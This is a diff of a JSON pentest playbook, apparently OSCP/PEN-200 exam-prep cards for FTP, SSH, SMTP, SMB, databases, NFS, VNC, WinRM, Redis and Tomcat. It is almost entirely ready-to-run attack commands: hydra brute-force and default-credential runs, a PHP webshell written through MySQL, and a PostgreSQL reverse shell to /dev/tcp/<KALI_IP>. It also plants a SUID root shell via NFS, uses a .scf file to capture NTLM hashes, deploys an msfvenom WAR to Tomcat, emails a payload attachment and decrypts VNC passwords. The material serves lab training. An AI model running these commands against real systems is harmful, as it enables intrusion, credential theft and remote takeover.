@@ -4744,8 +4744,8 @@
     "explanation": "Mirror the whole tree when write is refused. Read is still worth having - config files and backups live here"
    },
    {
-    "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f ftp://$IP",
-    "explanation": "Only once enumeration gave you real usernames. -f stops at the first hit"
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/ftp-betterdefaultpasslist.txt -I ftp://$IP",
+    "explanation": "Default user:pass pairs first - the mentor walkthroughs open FTP and SSH this way. Seconds, no lockout risk"
    }
   ],
   "expected": "The put prints a 226 Transfer complete, or 550 Permission denied. curl returns the file contents, your shell executing, or a 404. wget writes a directory tree under $IP. hydra prints a host login password line per valid pair.",
@@ -4784,6 +4784,18 @@
   ],
   "alternatives": [
    {
+    "cmd": "hydra -L users.txt -p '<PASS>' -I ftp://$IP",
+    "explanation": "Spray a password you already found across the user list. One password, every user - not the other way round"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f ftp://$IP",
+    "explanation": "Last resort, only once enumeration gave you real usernames. -f stops at the first hit"
+   },
+   {
+    "cmd": "nc -nv $IP 21",
+    "explanation": "Version routes by hand: ProFTPD 1.3.5 mod_copy takes SITE CPFR /path then SITE CPTO /var/www/html/x.php with no login; vsftpd 2.3.4 opens a shell on 6200 after a username ending in :) - searchsploit the exact version first"
+   },
+   {
     "cmd": "nmap -Pn --script ftp-anon -p '<ALL_FTP_PORTS>' $IP",
     "explanation": "Anonymous FTP is not only on 21 - lab boxes have shipped it on high ports, so test every port the scan called ftp"
    },
@@ -4807,7 +4819,7 @@
   ],
   "commands": [
    {
-    "cmd": "chmod 600 ./found_key && ssh -i ./found_key <USER>@$IP",
+    "cmd": "chmod 600 ./found_key && ssh -i ./found_key '<USER>'@$IP",
     "explanation": "Any private key you recovered from a share, a web directory or a database. SSH refuses a key with loose permissions"
    },
    {
@@ -4819,7 +4831,7 @@
     "explanation": "Spray credentials you already hold across the user list. Not a wordlist run - a reuse test"
    },
    {
-    "cmd": "hydra -l <USER> -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
+    "cmd": "hydra -l '<USER>' -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
     "explanation": "Last resort, one real username, -t 4 because SSH throttles and a higher rate just produces false negatives"
    }
   ],
@@ -4859,6 +4871,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt -I ssh://$IP",
+    "explanation": "Default user:pass pairs before any spray. The BitForge walkthrough got in exactly this way"
+   },
+   {
     "cmd": "ssh -i ./found_key -o PubkeyAcceptedKeyTypes=+ssh-rsa -o HostKeyAlgorithms=+ssh-rsa '<USER>'@$IP",
     "explanation": "An old RSA key against a current OpenSSH client is refused by policy, not by the server - this re-enables it"
    },
@@ -4890,7 +4906,7 @@
     "explanation": "Talk to the service by hand. VRFY, EXPN and RCPT TO are how you confirm which users exist"
    },
    {
-    "cmd": "swaks --to <USER>@<DOMAIN> --from admin@<DOMAIN> --server $IP --body \"<BODY>\"",
+    "cmd": "swaks --to '<USER>'@'<DOMAIN>' --from admin@'<DOMAIN>' --server $IP --body \"<BODY>\"",
     "explanation": "Test whether the server relays for you. A delivered message to an external address is an open relay"
    },
    {
@@ -4898,8 +4914,8 @@
     "explanation": "Cash in a credential you already hold. Mailboxes carry passwords for every other service"
    },
    {
-    "cmd": "nxc smtp $IP -u users.txt -p '<PASS>'",
-    "explanation": "Spray one known password across the user list rather than many passwords at one user"
+    "cmd": "hydra -L users.txt -p '<PASS>' -I smtp://$IP",
+    "explanation": "Spray one known password across the user list rather than many passwords at one user. nxc has no smtp module - hydra is the tool"
    }
   ],
   "expected": "The nc session prints a 220 banner and responds to each verb with a 250, 252 or 550 code. swaks prints the full SMTP conversation and whether the message was accepted. A successful curl prints the IMAP EXAMINE response with a message count; a failure prints AUTHENTICATIONFAILED.",
@@ -4946,6 +4962,14 @@
    {
     "cmd": "curl -sv --url 'pop3://$IP' --user '<USER>:<PASS>'",
     "explanation": "The same credential test without typing the protocol"
+   },
+   {
+    "cmd": "swaks --to '<USER>'@'<DOMAIN>' --from it@'<DOMAIN>' --server $IP --body @body.txt --attach @config.Library-ms",
+    "explanation": "Deliver a client-side payload to a user you enumerated (PEN-200 §27.3.2) - the .Library-ms or macro document from Client-Side Attacks. Only worth it where something reads mail"
+   },
+   {
+    "cmd": "smtp-user-enum -M RCPT -U users.txt -t $IP",
+    "explanation": "User enumeration when VRFY is disabled: -M RCPT or -M EXPN. 250/252 exists, 550 does not"
    }
   ]
  },
@@ -5040,11 +5064,11 @@
     "explanation": "The direct attempt. Try root first, then every username enumeration produced"
    },
    {
-    "cmd": "rsh $IP -l <USER> id",
+    "cmd": "rsh $IP -l '<USER>' id",
     "explanation": "Run a single command instead of taking a session - faster for testing a list of usernames"
    },
    {
-    "cmd": "finger <USER>@$IP",
+    "cmd": "finger '<USER>'@$IP",
     "explanation": "Confirm which accounts exist and which are logged in, before spending attempts on names that do not"
    }
   ],
@@ -5108,11 +5132,11 @@
     "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from"
    },
    {
-    "cmd": "nxc smb $IP -u <USER> -p <PASS> -x whoami",
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -x whoami",
     "explanation": "Command execution with a credential. Drop -x and add --shares or --sam to see what the account reaches first"
    },
    {
-    "cmd": "impacket-psexec <DOMAIN>/<USER>:<PASS>@$IP",
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails"
    },
    {
@@ -5152,9 +5176,22 @@
     "id": "v3-sa-4",
     "title": "SMB enumeration (139, 445)",
     "why": "what this card consumes - run it first"
+   },
+   {
+    "id": "v3-ad-6a",
+    "title": "NTLM relay",
+    "why": "relay the captured auth to a host where that user is local admin and signing is off, instead of cracking it"
    }
   ],
   "alternatives": [
+   {
+    "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\<KALI_IP>\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
+    "explanation": "Writable share: drop a .scf whose icon is a UNC path to you. Anyone who browses the share authenticates to your listener - forced auth, not poisoning, so it is exam-legal"
+   },
+   {
+    "cmd": "sudo impacket-smbserver share . -smb2support",
+    "explanation": "The listener that catches the Net-NTLMv2 from the .scf (or from xp_dirtree, or a UNC in an LFI). Then hashcat -m 5600. Responder only in -A analyse mode - poisoning is prohibited"
+   },
    {
     "cmd": "smbclient -N //$IP/'<SHARE>'",
     "explanation": "Interactive. Then: mask \"\" then recurse ON then prompt OFF then mget * - mget silently pulls nothing if the mask is left at its default"
@@ -5203,19 +5240,19 @@
   ],
   "commands": [
    {
-    "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP NET-SNMP-EXTEND-MIB::nsExtendObjects",
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP NET-SNMP-EXTEND-MIB::nsExtendObjects",
     "explanation": "List any commands the daemon is already configured to run. Sometimes the box hands you this with no write needed"
    },
    {
-    "cmd": "snmpset -v2c -c <COMMUNITY> $IP nsExtendStatus.\\\"x\\\" i 6",
+    "cmd": "snmpset -v2c -c '<COMMUNITY>' $IP nsExtendStatus.\\\"x\\\" i 6",
     "explanation": "Probe for write access with a harmless delete of a non-existent entry. noSuchName means read-only"
    },
    {
-    "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP 1.3.6.1.4.1.77.1.2.25",
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.77.1.2.25",
     "explanation": "Windows user accounts over SNMP - usernames for spraying when write is not available"
    },
    {
-    "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP 1.3.6.1.2.1.25.4.2.1.2",
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.4.2.1.2",
     "explanation": "Running process names, which name the software to attack and sometimes show credentials in a command line"
    }
   ],
@@ -5296,19 +5333,19 @@
   ],
   "commands": [
    {
-    "cmd": "rsync -av --list-only rsync://$IP/<MODULE>/",
+    "cmd": "rsync -av --list-only rsync://$IP/'<MODULE>'/",
     "explanation": "List a module without pulling it. Do this first so you know the size and shape before committing"
    },
    {
-    "cmd": "rsync -av rsync://$IP/<MODULE>/ ./loot-rsync/",
+    "cmd": "rsync -av rsync://$IP/'<MODULE>'/ ./loot-rsync/",
     "explanation": "Pull the module down for offline review"
    },
    {
-    "cmd": "rsync -av ./payload rsync://$IP/<MODULE>/",
+    "cmd": "rsync -av ./payload rsync://$IP/'<MODULE>'/",
     "explanation": "Test write. A module exporting a home directory lets you place authorized_keys; one exporting a webroot takes a shell"
    },
    {
-    "cmd": "rsync -av -e \"ssh -p 873\" <USER>@$IP:/etc/shadow ./",
+    "cmd": "rsync -av -e \"ssh -p 873\" '<USER>'@$IP:/etc/shadow ./",
     "explanation": "Only when the daemon is rsync over SSH rather than the bare protocol - the two look alike in a scan"
    }
   ],
@@ -5367,8 +5404,8 @@
   ],
   "commands": [
    {
-    "cmd": "impacket-mssqlclient <DOMAIN>/<USER>:<PASS>@$IP -windows-auth",
-    "explanation": "Log in. Drop -windows-auth for a SQL login rather than a domain one"
+    "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
+    "explanation": "Log in. Drop -windows-auth for a SQL login rather than a domain one. The xp_cmdshell shell runs as the service account, which usually holds SeImpersonatePrivilege - straight to a Potato"
    },
    {
     "cmd": "enable_xp_cmdshell",
@@ -5376,7 +5413,7 @@
    },
    {
     "cmd": "EXEC master..xp_dirtree '\\\\\\\\<KALI_IP>\\\\share',1,1",
-    "explanation": "Force the service account to authenticate to your responder and capture its NetNTLM hash. Works without sysadmin"
+    "explanation": "Force the service account to authenticate to your SMB listener (sudo impacket-smbserver share . -smb2support) and capture its Net-NTLMv2 for hashcat -m 5600. Works without sysadmin. Poisoning is banned; a listener is not"
    },
    {
     "cmd": "enum_impersonate",
@@ -5427,8 +5464,8 @@
     "explanation": "Walks the impersonation chain to sysadmin for you. ACTION=rollback undoes it when you are done"
    },
    {
-    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -x 'whoami'",
-    "explanation": "Command execution without an interactive session; -X runs PowerShell instead. Enables xp_cmdshell itself"
+    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' --local-auth -x 'whoami'",
+    "explanation": "Command execution without an interactive session; --local-auth for a SQL login, drop it for a domain one; -X runs PowerShell. Enables xp_cmdshell itself"
    },
    {
     "cmd": "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;",
@@ -5472,7 +5509,7 @@
     "explanation": "The SID comes first - every later step needs it and it is not usually guessable"
    },
    {
-    "cmd": "nmap -Pn --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> $IP",
+    "cmd": "nmap -Pn --script oracle-brute -p 1521 --script-args oracle-brute.sid='<SID>' $IP",
     "explanation": "Default account check. scott/tiger, system/manager and dbsnmp/dbsnmp are the usual hits"
    },
    {
@@ -5540,7 +5577,7 @@
   ],
   "commands": [
    {
-    "cmd": "mkdir -p /mnt/nfs && sudo mount -t nfs -o vers=3 $IP:/<EXPORT> /mnt/nfs",
+    "cmd": "mkdir -p /mnt/nfs && sudo mount -t nfs -o vers=3 $IP:/'<EXPORT>' /mnt/nfs",
     "explanation": "Mount the export. vers=3 avoids the identity mapping in NFSv4 that gets in the way of the trick below"
    },
    {
@@ -5548,7 +5585,7 @@
     "explanation": "Plant a SUID root shell. This only works when the export is no_root_squash - your root becomes their root"
    },
    {
-    "cmd": "/<EXPORT_PATH_ON_TARGET>/rootbash -p",
+    "cmd": "/'<EXPORT_PATH_ON_TARGET>'/rootbash -p",
     "explanation": "Run from a shell on the target. -p keeps the effective uid, without it bash drops the privilege"
    },
    {
@@ -5597,12 +5634,16 @@
   "priority": 10,
   "alternatives": [
    {
-    "cmd": "sudo mount -t nfs -o vers=3,nolock $IP:/<EXPORT> /mnt/nfs",
+    "cmd": "sudo mount -t nfs -o vers=3,nolock $IP:/'<EXPORT>' /mnt/nfs",
     "explanation": "nolock avoids the hang when the target statd is unreachable - the usual cause of a mount that never returns"
    },
    {
     "cmd": "sudo cp /usr/bin/python3 /mnt/nfs/px && sudo chmod 4755 /mnt/nfs/px",
     "explanation": "A SUID python when the target has no bash, or when a copied bash refuses to keep its privileges"
+   },
+   {
+    "cmd": "sudo useradd -u '<UID>' -M nfsuid && sudo -u nfsuid ls -la /mnt/nfs",
+    "explanation": "root_squash is on but the files belong to a numeric UID: create a local user with that UID and you can read (and often write) them"
    }
   ]
  },
@@ -5627,7 +5668,7 @@
     "explanation": "Sweep loopback ports through the proxy. Anything that answers is a service the port scan could never see"
    },
    {
-    "cmd": "curl -s -x socks5h://$IP:1080 http://<INTERNAL_IP>/ -D -",
+    "cmd": "curl -s -x socks5h://$IP:1080 http://'<INTERNAL_IP>'/ -D -",
     "explanation": "A SOCKS proxy instead, which carries anything rather than only HTTP"
    },
    {
@@ -5694,19 +5735,19 @@
   ],
   "commands": [
    {
-    "cmd": "mysql -h $IP -u <USER> -p<PASS> -e 'SELECT user,host,authentication_string FROM mysql.user;'",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT user,host,authentication_string FROM mysql.user;'",
     "explanation": "Dump the account table first. These hashes crack and the passwords are reused elsewhere"
    },
    {
-    "cmd": "mysql -h $IP -u <USER> -p<PASS> -e \"SELECT LOAD_FILE('/etc/passwd');\"",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('/etc/passwd');\"",
     "explanation": "Test file read. This is the FILE privilege check and costs one query"
    },
    {
-    "cmd": "mysql -h $IP -u <USER> -p<PASS> -e \"SELECT '<?php system(\\$_GET[0]); ?>' INTO OUTFILE '/var/www/html/s.php';\"",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT '<?php system(\\$_GET[0]); ?>' INTO OUTFILE '/var/www/html/s.php';\"",
     "explanation": "Write a webshell. Only works when secure_file_priv is empty and you know the webroot"
    },
    {
-    "cmd": "mysql -h $IP -u <USER> -p<PASS> -e 'SHOW VARIABLES LIKE \"secure_file_priv\";'",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW VARIABLES LIKE \"secure_file_priv\";'",
     "explanation": "Run this before the write - it tells you whether writing is possible at all and where to"
    }
   ],
@@ -5746,19 +5787,32 @@
     "id": "v6-svc-mysql",
     "title": "MySQL / MariaDB enumeration (3306)",
     "why": "what this card consumes - run it first"
+   },
+   {
+    "id": "v3-sa-36d",
+    "title": "MySQL running as root - UDF",
+    "why": "a root-running mysqld with FILE privilege is a privesc, not just a file write"
    }
   ],
   "alternatives": [
    {
-    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT @@plugin_dir;'",
+    "cmd": "mysql --skip-ssl -h $IP -u root -e 'SELECT version();'",
+    "explanation": "Default accounts first: root with no password, root:root, root:toor. --skip-ssl because this MariaDB client refuses old servers with a TLS error that looks like a wrong password"
+   },
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/mysql-betterdefaultpasslist.txt -I mysql://$IP",
+    "explanation": "The default-credential combo list when the blank root fails"
+   },
+   {
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT @@plugin_dir;'",
     "explanation": "Where a UDF library has to land. Without a writable plugin directory the UDF route is closed"
    },
    {
-    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');\"",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');\"",
     "explanation": "On Windows, read the web server config to find the real webroot before guessing where to write"
    },
    {
-    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW GRANTS;'",
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW GRANTS;'",
     "explanation": "Says in one line whether you hold FILE at all, which decides the rest of this stage"
    }
   ],
@@ -5781,15 +5835,15 @@
     "explanation": "Check the credential works before launching a client. Pwn3d! means the account can actually log on"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:<USER> /p:<PASS> /cert:ignore /dynamic-resolution +clipboard",
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution +clipboard",
     "explanation": "The session. +clipboard is what lets you paste commands in, which you will want immediately"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:<USER> /pth:<NTHASH> /cert:ignore",
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /pth:'<NTHASH>' /cert:ignore",
     "explanation": "Pass the hash. Needs Restricted Admin mode enabled on the target, which is not the default"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:<USER> /p:<PASS> /cert:ignore /drive:share,/home/kali/tools",
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /drive:share,/tmp",
     "explanation": "Mount a local directory into the session as a drive - the simplest file transfer into a GUI session"
    }
   ],
@@ -5856,19 +5910,19 @@
   ],
   "commands": [
    {
-    "cmd": "psql -h $IP -U <USER> -d postgres -c 'SELECT usename,usesuper FROM pg_user;'",
-    "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement"
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c 'SELECT usename,usesuper FROM pg_user;'",
+    "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement. postgres:postgres is the default pair to try first"
    },
    {
-    "cmd": "psql -h $IP -U <USER> -d postgres -c \"CREATE TABLE c(o text); COPY c FROM PROGRAM 'id'; SELECT * FROM c;\"",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"CREATE TABLE c(o text); COPY c FROM PROGRAM 'id'; SELECT * FROM c;\"",
     "explanation": "Command execution. Replace id with your reverse shell one-liner once it works"
    },
    {
-    "cmd": "psql -h $IP -U <USER> -d postgres -c \"SELECT pg_read_file('/etc/passwd');\"",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT pg_read_file('/etc/passwd');\"",
     "explanation": "File read as a fallback when the program privilege is missing but superuser-ish rights remain"
    },
    {
-    "cmd": "psql -h $IP -U <USER> -l",
+    "cmd": "psql -h $IP -U '<USER>' -l",
     "explanation": "List databases, then read each one - application credentials here are reused constantly"
    }
   ],
@@ -5912,12 +5966,16 @@
   ],
   "alternatives": [
    {
-    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\\"';\"",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/'<KALI_IP>'/4444 0>&1\\\"';\"",
     "explanation": "Straight to a reverse shell, no table needed. Start your listener first"
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT * FROM pg_shadow;\"",
     "explanation": "Hashes for every role. md5 here is md5 of password+username, so hashcat needs mode 11100 and the username"
+   },
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/postgres-betterdefaultpasslist.txt -I postgres://$IP",
+    "explanation": "Default pairs when postgres:postgres is refused"
    }
   ],
   "priority": 22
@@ -5939,8 +5997,8 @@
     "explanation": "The direct attempt. A server with no authentication connects straight to the desktop"
    },
    {
-    "cmd": "vncpwd ./recovered.passwd",
-    "explanation": "Decrypt a stored password file taken from a share or a home directory - the key is fixed and public"
+    "cmd": "openssl enc -des-cbc -d -nopad -K e84ad660c4721ae0 -iv 0000000000000000 -in recovered.passwd",
+    "explanation": "Decrypt a stored password file taken from a share or a home directory. The key is fixed and public (e84ad660c4721ae0) - vncpwd is not on this Kali, openssl does the same job"
    },
    {
     "cmd": "hydra -P /usr/share/wordlists/rockyou.txt -s 5900 $IP vnc",
@@ -5983,8 +6041,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "echo -n e84ad660c4721ae0 | xxd -r -p > /tmp/vnckey && openssl enc -des-cbc -d -nopad -K e84ad660c4721ae0 -iv 0000000000000000 -in recovered.passwd",
-    "explanation": "The fixed VNC key is e84ad660c4721ae0 and has been public for years - any passwd file you can read is a password you have"
+    "cmd": "nxc vnc $IP -P /usr/share/wordlists/rockyou.txt",
+    "explanation": "The same password-only run through nxc, which reports the hit in one line"
    }
   ],
   "install": "vncviewer is installed. vncpwd is not packaged on this box - decrypt a recovered passwd file with a short Python script or an online-free local tool.",
@@ -6082,7 +6140,7 @@
   ],
   "commands": [
    {
-    "cmd": "nxc winrm $IP -u users.txt -p <PASS> --continue-on-success",
+    "cmd": "nxc winrm $IP -u users.txt -p '<PASS>' --continue-on-success",
     "explanation": "Test the whole user list before committing to a session. Pwn3d! marks the accounts that will actually log in"
    },
    {
@@ -6094,7 +6152,7 @@
     "explanation": "Pass the hash. No cracking needed - the NT hash alone is enough for WinRM"
    },
    {
-    "cmd": "evil-winrm -i $IP -u <USER> -p <PASS> -s ./scripts/",
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -s ./scripts/",
     "explanation": "Mount a local script directory so you can load winPEAS or PowerView straight into memory"
    }
   ],
@@ -6289,7 +6347,7 @@
     "explanation": "Cron write when there is no webroot and no SSH. Needs the redis user to be root, which is common"
    },
    {
-    "cmd": "redis-cli -h $IP slaveof <KALI_IP> 6379",
+    "cmd": "redis-cli -h $IP slaveof '<KALI_IP>' 6379",
     "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable"
    },
    {
@@ -6385,15 +6443,15 @@
   ],
   "commands": [
    {
-    "cmd": "curl -s -u <USER>:<PASS> http://$IP:8080/manager/text/list",
+    "cmd": "curl -s -u '<USER>':'<PASS>' http://$IP:8080/manager/text/list",
     "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs"
    },
    {
-    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=<KALI_IP> LPORT=<PORT> -f war -o rev.war",
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST='<KALI_IP>' LPORT='<PORT>' -f war -o rev.war",
     "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target"
    },
    {
-    "cmd": "curl -s -u <USER>:<PASS> --upload-file rev.war \"http://$IP:8080/manager/text/deploy?path=/rev\"",
+    "cmd": "curl -s -u '<USER>':'<PASS>' --upload-file rev.war \"http://$IP:8080/manager/text/deploy?path=/rev\"",
     "explanation": "Deploy it. Start your listener before the next step, not after"
    },
    {
